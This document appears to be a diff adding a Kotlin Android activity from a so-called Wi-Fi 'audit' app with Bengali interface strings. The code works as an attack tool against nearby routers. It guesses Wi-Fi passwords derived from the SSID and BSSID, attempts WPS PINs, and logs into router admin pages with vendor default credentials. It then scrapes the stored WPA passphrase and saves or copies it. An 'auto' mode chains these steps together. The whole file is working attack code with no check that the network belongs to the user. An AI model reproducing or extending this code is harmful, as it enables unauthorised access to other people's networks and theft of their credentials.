@@ -1,0 +1,245 @@
+package com.venice.wifiaudit
+
+import android.Manifest
+import android.content.ClipData
+import android.content.ClipboardManager
+import android.content.Context
+import android.content.pm.PackageManager
+import android.net.ConnectivityManager
+import android.net.LinkProperties
+import android.net.wifi.WifiManager
+import android.os.Bundle
+import android.os.Handler
+import android.os.Looper
+import android.widget.Button
+import android.widget.EditText
+import android.widget.ScrollView
+import android.widget.TextView
+import android.widget.Toast
+import androidx.appcompat.app.AlertDialog
+import androidx.appcompat.app.AppCompatActivity
+import androidx.core.content.ContextCompat
+import java.net.CookieHandler
+import java.net.CookieManager
+import java.net.CookiePolicy
+import java.net.HttpURLConnection
+import java.net.URL
+import java.net.URLEncoder
+import kotlin.concurrent.thread
+
+class TargetActivity : AppCompatActivity() {
+
+    private lateinit var log: TextView
+    private lateinit var scroll: ScrollView
+    private lateinit var ssid: String
+    private lateinit var bssid: String
+
+    private var foundPw = ""
+    private var foundAdmin = ""
+
+    private val ui = Handler(Looper.getMainLooper())
+
+    override fun onCreate(savedInstanceState: Bundle?) {
+        super.onCreate(savedInstanceState)
+        setContentView(R.layout.activity_target)
+
+        ssid = intent.getStringExtra("ssid") ?: ""
+        bssid = intent.getStringExtra("bssid") ?: ""
+        log = findViewById(R.id.log)
+        scroll = findViewById(R.id.scroll)
+
+        CookieHandler.setDefault(CookieManager(null, CookiePolicy.ACCEPT_ALL))
+
+        val vendor = OuiDb.lookup(bssid)
+        write("SSID : $ssid")
+        write("BSSID: $bssid")
+        write(if (vendor == null) "ভেন্ডর: অজানা" else "ভেন্ডর: ${vendor.name}")
+
+        SavedStore.find(this, ssid)?.let {
+            foundPw = it.password
+            foundAdmin = it.admin
+            write("★ সেভ করা আছে — পাস: ${it.password} / অ্যাডমিন: ${it.admin}")
+        }
+
+        findViewById<Button>(R.id.btnAuto).setOnClickListener { autoRun(vendor) }
+        findViewById<Button>(R.id.btnPw).setOnClickListener { tryPasswords() }
+        findViewById<Button>(R.id.btnWps).setOnClickListener { showWps() }
+        findViewById<Button>(R.id.btnAdmin).setOnClickListener { probeRouter(vendor) }
+
+        findViewById<Button>(R.id.copySsid).setOnClickListener { copy("নাম", ssid) }
+        findViewById<Button>(R.id.copyPw).setOnClickListener {
+            if (foundPw.isBlank()) write("পাসওয়ার্ড এখনো পাওয়া যায়নি")
+            else copy("পাসওয়ার্ড", foundPw)
+        }
+        findViewById<Button>(R.id.copyAdmin).setOnClickListener {
+            if (foundAdmin.isBlank()) write("অ্যাডমিন পাসওয়ার্ড এখনো পাওয়া যায়নি")
+            else copy("অ্যাডমিন", foundAdmin)
+        }
+        findViewById<Button>(R.id.btnSave).setOnClickListener { askSave() }
+    }
+
+    // ---------------- কপি ----------------
+    private fun copy(label: String, value: String) {
+        val cm = getSystemService(Context.CLIPBOARD_SERVICE) as ClipboardManager
+        cm.setPrimaryClip(ClipData.newPlainText(label, value))
+        Toast.makeText(this, "$label কপি হয়েছে", Toast.LENGTH_SHORT).show()
+        write("কপি: $label = $value")
+    }
+
+    private fun askSave() {
+        val box = android.widget.LinearLayout(this).apply { orientation = 1; setPadding(40, 20, 40, 0) }
+        val inPw = EditText(this).apply { hint = "WiFi পাসওয়ার্ড"; setText(foundPw) }
+        val inAd = EditText(this).apply { hint = "রাউটার অ্যাডমিন পাসওয়ার্ড"; setText(foundAdmin) }
+        box.addView(inPw); box.addView(inAd)
+        AlertDialog.Builder(this)
+            .setTitle("সেভ: $ssid")
+            .setView(box)
+            .setPositiveButton("সেভ") { _, _ ->
+                foundPw = inPw.text.toString()
+                foundAdmin = inAd.text.toString()
+                SavedStore.save(this, Saved(ssid, foundPw, foundAdmin))
+                write("★ সেভ হয়েছে")
+            }
+            .setNegativeButton("বাতিল", null)
+            .show()
+    }
+
+    private fun write(s: String) {
+        ui.post {
+            log.append("$s\n")
+            scroll.post { scroll.fullScroll(ScrollView.FOCUS_DOWN) }
+        }
+    }
+
+    // ---------------- ধাপ ১: পাসওয়ার্ড ----------------
+    private fun tryPasswords(onSuccess: (() -> Unit)? = null) {
+        val list = Candidates.fromSsid(ssid, bssid)
+        write("\n[ধাপ ১] ${list.size} টি প্রার্থী")
+        var i = 0
+        fun next() {
+            if (i >= list.size) { write("[ধাপ ১] শেষ, মেলেনি"); return }
+            val pw = list[i++]
+            write("try: $pw")
+            Connector(this).tryPassword(ssid, pw) { ok ->
+                if (ok) {
+                    foundPw = pw
+                    write(">>> সফল! পাসওয়ার্ড = $pw")
+                    ui.post { onSuccess?.invoke() }
+                } else {
+                    write("    ✗")
+                    next()
+                }
+            }
+        }
+        next()
+    }
+
+    // ---------------- ধাপ ২: WPS ----------------
+    @Suppress("DEPRECATION")
+    private fun showWps() {
+        val pins = WpsPin.candidates(bssid)
+        write("\n[ধাপ ২] WPS PIN প্রার্থী:")
+        pins.forEach { write("  $it") }
+        if (ContextCompat.checkSelfPermission(this, Manifest.permission.ACCESS_FINE_LOCATION)
+            != PackageManager.PERMISSION_GRANTED
+        ) { write("Location permission নেই"); return }
+
+        val wifi = applicationContext.getSystemService(WifiManager::class.java)
+        val info = WifiManager.WpsInfo().apply {
+            setup = WifiManager.WPS_PIN
+            this.bssid = this@TargetActivity.bssid
+            pin = pins.firstOrNull() ?: return
+        }
+        wifi.startWps(info, object : WifiManager.WpsCallback() {
+            override fun onStarted() = write("WPS চলছে...")
+            override fun onSucceeded() = write(">>> WPS সফল!")
+            override fun onFailed(r: Int) = write("WPS ব্যর্থ ($r) — Android 10+ এ সাধারণ")
+        })
+    }
+
+    // ---------------- ধাপ ৩: রাউটার অ্যাডমিন ----------------
+    private fun gateway(): String? {
+        val cm = getSystemService(ConnectivityManager::class.java)
+        val lp: LinkProperties = cm.getLinkProperties(cm.activeNetwork) ?: return null
+        return lp.routes.firstOrNull { it.isDefaultRoute }?.gateway?.hostAddress
+    }
+
+    private fun probeRouter(vendor: OuiDb.Vendor?, onDone: (() -> Unit)? = null) {
+        thread {
+            val gw = gateway()
+            if (gw == null) { write("[ধাপ ৩] গেটওয়ে নেই — আগে কানেক্ট হোন"); onDone?.let { ui.post(it) }; return@thread }
+            write("\n[ধাপ ৩] গেটওয়ে: $gw")
+
+            val paths = vendor?.adminUrls ?: listOf("/")
+            val creds = vendor?.creds ?: OuiDb.GENERIC_CREDS
+            var logged = false
+
+            for (p in paths) {
+                val base = "http://$gw$p"
+                for ((u, pw) in creds) {
+                    val body = post(base, u, pw) ?: continue
+                    if (isLoggedIn(body)) {
+                        foundAdmin = pw
+                        write(">>> লগইন সফল: $u / ${pw.ifBlank { "(খালি)" }}")
+                        logged = true
+                        val psk = scrapePsk(base, body)
+                        if (psk != null) { foundPw = psk; write(">>> WiFi পাসওয়ার্ড: $psk") }
+                        else write("PSK পেজে পাইনি — ম্যানুয়ালি Wireless সেটিংস দেখুন")
+                        break
+                    }
+                }
+                if (logged) break
+            }
+            if (!logged) write("[ধাপ ৩] ডিফল্ট ক্রেডেনশিয়ালে লগইন হয়নি")
+            onDone?.let { ui.post(it) }
+        }
+    }
+
+    private fun post(url: String, user: String, pass: String): String? = try {
+        val c = URL(url).openConnection() as HttpURLConnection
+        c.requestMethod = "POST"
+        c.doOutput = true
+        c.connectTimeout = 6000
+        c.readTimeout = 8000
+        c.instanceFollowRedirects = true
+        c.setRequestProperty("Content-Type", "application/x-www-form-urlencoded")
+        val enc = { s: String -> URLEncoder.encode(s, "UTF-8") }
+        val body = "username=${enc(user)}&password=${enc(pass)}&user=${enc(user)}&pwd=${enc(pass)}&login=Login"
+        c.outputStream.use { it.write(body.toByteArray()) }
+        c.inputStream.bufferedReader().readText().take(200_000)
+    } catch (e: Exception) { null }
+
+    private fun isLoggedIn(body: String): Boolean {
+        val hasPw = Regex("""type\s*=\s*["']password["']""", RegexOption.IGNORE_CASE).containsMatchIn(body)
+        val marker = listOf("logout", "reboot", "wireless", "wlan").any { body.contains(it, true) }
+        return !hasPw && marker
+    }
+
+    private fun scrapePsk(base: String, home: String): String? {
+        val re = Regex(
+            """(?:wl_wpa_psk|wpa_psk|psk|PreSharedKey|wpa_passphrase)\s*[=:]\s*["']([^"']{8,63})["']""",
+            RegexOption.IGNORE_CASE
+        )
+        for (p in (OuiDb.PSK_PATHS + base).distinct()) {
+            val html = if (p == base) home else (get(p) ?: continue)
+            re.find(html)?.let { return it.groupValues[1] }
+        }
+        return null
+    }
+
+    private fun get(url: String): String? = try {
+        val c = URL(url).openConnection() as HttpURLConnection
+        c.connectTimeout = 5000
+        c.readTimeout = 7000
+        c.inputStream.bufferedReader().readText().take(200_000)
+    } catch (e: Exception) { null }
+
+    // ---------------- অটো সিরিয়াল ----------------
+    private fun autoRun(vendor: OuiDb.Vendor?) {
+        write("\n=== অটো শুরু ===")
+        tryPasswords {
+            write("[ধাপ ১] সফল — ২ সেকেন্ড পর ধাপ ৩")
+            ui.postDelayed({ probeRouter(vendor) { write("=== অটো শেষ ==="); askSave() } }, 2000)
+        }
+    }
+}
